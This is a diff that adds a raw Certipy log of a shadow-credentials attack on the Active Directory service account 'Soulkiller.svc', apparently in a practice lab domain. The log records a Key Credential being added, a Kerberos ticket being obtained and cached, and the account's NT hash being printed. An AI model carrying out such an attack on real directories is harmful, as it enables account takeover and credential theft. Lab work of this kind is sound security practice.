@@ -1,0 +1,21 @@
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Targeting user 'Soulkiller.svc'
+[*] Generating certificate
+[*] Certificate generated
+[*] Generating Key Credential
+[*] Key Credential generated with DeviceID 'a52f1a9b02a7488681c8c0298c46ea46'
+[*] Adding Key Credential with device ID 'a52f1a9b02a7488681c8c0298c46ea46' to the Key Credentials for 'Soulkiller.svc'
+[*] Successfully added Key Credential with device ID 'a52f1a9b02a7488681c8c0298c46ea46' to the Key Credentials for 'Soulkiller.svc'
+[*] Authenticating as 'Soulkiller.svc' with the certificate
+[*] Certificate identities:
+[*]     No identities found in this certificate
+[*] Using principal: 'soulkiller.svc@hacksmarter.local'
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saving credential cache to 'soulkiller.svc.ccache'
+[*] Wrote credential cache to 'soulkiller.svc.ccache'
+[*] Trying to retrieve NT hash for 'soulkiller.svc'
+[*] Restoring the old Key Credentials for 'Soulkiller.svc'
+[*] Successfully restored the old Key Credentials for 'Soulkiller.svc'
+[*] NT hash for 'Soulkiller.svc': f4ab68f27303bcb4024650d8fc5f973a
